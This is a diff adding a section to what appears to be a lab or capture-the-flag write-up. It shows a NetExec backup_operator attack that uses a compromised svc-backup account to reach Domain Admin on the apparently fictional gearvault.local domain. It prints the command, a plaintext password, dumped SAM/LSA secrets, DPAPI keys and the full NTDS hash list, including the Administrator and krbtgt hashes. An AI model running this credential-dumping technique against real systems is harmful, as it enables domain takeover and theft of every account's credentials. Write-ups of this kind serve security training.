@@ -995,3 +995,57 @@ SMB         10.0.0.4        445    DC01             [+] gearvault.local\svc-back
 
 Now this account is enabled, and now compromised!
 
+# Domain Admin!
+
+```python
+❯❯❯ nxc smb dc01.gearvault.local -u svc-backup -p 'Backup#Svc2026' -M backup_operator
+SMB         10.0.0.4        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:gearvault.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\svc-backup:Backup#Svc2026 
+BACKUP_O... 10.0.0.4        445    DC01             [*] Triggering RemoteRegistry to start through named pipe...
+BACKUP_O... 10.0.0.4        445    DC01             Saved HKLM\SAM to \\10.0.0.4\SYSVOL\SAM_jBXvoKZH
+BACKUP_O... 10.0.0.4        445    DC01             Saved HKLM\SECURITY to \\10.0.0.4\SYSVOL\SECURITY_jBXvoKZH
+BACKUP_O... 10.0.0.4        445    DC01             [*] Attempting to retrieve boot key live from the remote registry...
+BACKUP_O... 10.0.0.4        445    DC01             Boot key retrieved live -- skipping SYSTEM hive save/download.
+SMB         10.0.0.4        445    DC01             [*] Copying 'SAM_jBXvoKZH' to '/home/kali/.nxc/logs/DC01_10.0.0.4_2026-12-06_180958.SAM'
+SMB         10.0.0.4        445    DC01             [+] File 'SAM_jBXvoKZH' was downloaded to '/home/kali/.nxc/logs/DC01_10.0.0.4_2026-12-06_180958.SAM'
+SMB         10.0.0.4        445    DC01             [*] Copying 'SECURITY_jBXvoKZH' to '/home/kali/.nxc/logs/DC01_10.0.0.4_2026-12-06_180958.SECURITY'
+SMB         10.0.0.4        445    DC01             [+] File 'SECURITY_jBXvoKZH' was downloaded to '/home/kali/.nxc/logs/DC01_10.0.0.4_2026-12-06_180958.SECURITY'
+BACKUP_O... 10.0.0.4        445    DC01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:7b55bd1a56f12659bdc0ceb943532b85:::
+BACKUP_O... 10.0.0.4        445    DC01             Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+BACKUP_O... 10.0.0.4        445    DC01             DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+BACKUP_O... 10.0.0.4        445    DC01             GEARVAULT\DC01$:aes256-cts-hmac-sha1-96:dcc19b453e3ec1d0bb3a4088d92141b597c9aec6fdff8fd13cc1c5369f91a214
+BACKUP_O... 10.0.0.4        445    DC01             GEARVAULT\DC01$:aes128-cts-hmac-sha1-96:2a9e34966999d39537a8fb7e18eb132b
+BACKUP_O... 10.0.0.4        445    DC01             GEARVAULT\DC01$:des-cbc-md5:29ae43d5ecba2a57
+BACKUP_O... 10.0.0.4        445    DC01             GEARVAULT\DC01$:plain_password_hex:5ed59fe6e6e78ea5c12a6f40c5751fed226874c9afb29fa0369b10dada61b6db13bd1d2402269e518b0d53c59b56c2e352234f4b3ac2ff14d6cca5f9e13ed3f39ac0d6d7c8186f80e6637b06e9a7246b10498ccb3d152f03ba4954529a059d8bb7a77bd2a1bc911ff8de1165b8c55bda34d368323127dbc75774f1e3482fbbd0d70dfd4fb7624227b56cda574d35f7cfc6ecdbf36dcdd341b76bb839e95dbedef62b9aeedc1a684de146007cc6b9a8c035206b9016308db72d14593221c1284c4c6aad9c32fb69cd4fe47eb4841e09980756585b6327012154d6ee6b7fb494042b903f6d9b564837bd8f5ece793c9bca
+BACKUP_O... 10.0.0.4        445    DC01             GEARVAULT\DC01$:aad3b435b51404eeaad3b435b51404ee:ef04826dbc4e08a226f8f7e9f7f13fde:::
+BACKUP_O... 10.0.0.4        445    DC01             dpapi_machinekey:0xf6c6e0d4b509ff70e201bea57d56d742247d561d
+dpapi_userkey:0xa9f543560aa072014352b55f7bed663071150c1b
+BACKUP_O... 10.0.0.4        445    DC01             NL$KM:d6f91ebe2095216a88221f5c92ce2c8abbcf2c385953a43aefa003daeaa5a8cf0e6f9192023e5b4540e2c7a8d5da8b116d776b5f3f7848120fbfa8ce06c2c67c
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\DC01$:ef04826dbc4e08a226f8f7e9f7f13fde 
+BACKUP_O... 10.0.0.4        445    DC01             [*] Dumping NTDS using DC01$...
+SMB         10.0.0.4        445    DC01             [-] RemoteOperations failed: DCERPC Runtime Error: code: 0x5 - rpc_s_access_denied 
+SMB         10.0.0.4        445    DC01             [+] Dumping the NTDS, this could take a while so go grab a redbull...
+SMB         10.0.0.4        445    DC01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:dd8b98b5c8b8465dcee4360c9581aca9:::
+SMB         10.0.0.4        445    DC01             Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB         10.0.0.4        445    DC01             krbtgt:502:aad3b435b51404eeaad3b435b51404ee:433effd5a1575cb2d7e767a104109ed7:::
+SMB         10.0.0.4        445    DC01             gearvault.local\b.brown:1105:aad3b435b51404eeaad3b435b51404ee:a0f915f9106df4fe1e26eb03be53b5c9:::
+SMB         10.0.0.4        445    DC01             gearvault.local\a.carter:1108:aad3b435b51404eeaad3b435b51404ee:2b5e0a5a41b0c80bcfe599227684fb76:::
+SMB         10.0.0.4        445    DC01             gearvault.local\d.nguyen:1109:aad3b435b51404eeaad3b435b51404ee:ef285d2c27bd51a0af434040f2abd8e7:::
+SMB         10.0.0.4        445    DC01             gearvault.local\r.patel:1110:aad3b435b51404eeaad3b435b51404ee:0771e554bc8445fc6382bb0a20d8409d:::
+SMB         10.0.0.4        445    DC01             gearvault.local\m.kelly:1111:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+SMB         10.0.0.4        445    DC01             gearvault.local\c.sanches:1114:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+SMB         10.0.0.4        445    DC01             gearvault.local\svc-backup:1115:aad3b435b51404eeaad3b435b51404ee:b2757250ca5c51ba147f8290277ef407:::
+SMB         10.0.0.4        445    DC01             gearvault.local\svc-useradmin:1116:aad3b435b51404eeaad3b435b51404ee:09779e6dd11fa3feda1eb41783488e8b:::
+SMB         10.0.0.4        445    DC01             DC01$:1000:aad3b435b51404eeaad3b435b51404ee:ef04826dbc4e08a226f8f7e9f7f13fde:::
+SMB         10.0.0.4        445    DC01             SHOP-WEB01$:1103:aad3b435b51404eeaad3b435b51404ee:1b31eb277666940716d126e48e31aa67:::
+SMB         10.0.0.4        445    DC01             [+] Dumped 13 NTDS hashes to /home/kali/.nxc/logs/ntds/DC01_10.0.0.4_2026-12-06_180958.ntds of which 11 were added to the database
+SMB         10.0.0.4        445    DC01             [*] To extract only enabled accounts from the output file, run the following command: 
+SMB         10.0.0.4        445    DC01             [*] grep -iv disabled /home/kali/.nxc/logs/ntds/DC01_10.0.0.4_2026-12-06_180958.ntds | cut -d ':' -f1
+BACKUP_O... 10.0.0.4        445    DC01             [*] Using Administrator to clean up files...
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\Administrator:dd8b98b5c8b8465dcee4360c9581aca9 (Pwn3d!)
+BACKUP_O... 10.0.0.4        445    DC01             [*] Cleaning dump with user Administrator on domain gearvault.local
+BACKUP_O... 10.0.0.4        445    DC01             [*] Successfully deleted dump files !
+```
+
+Now using the creds i can simply exploit backup perms using the nxc module
+
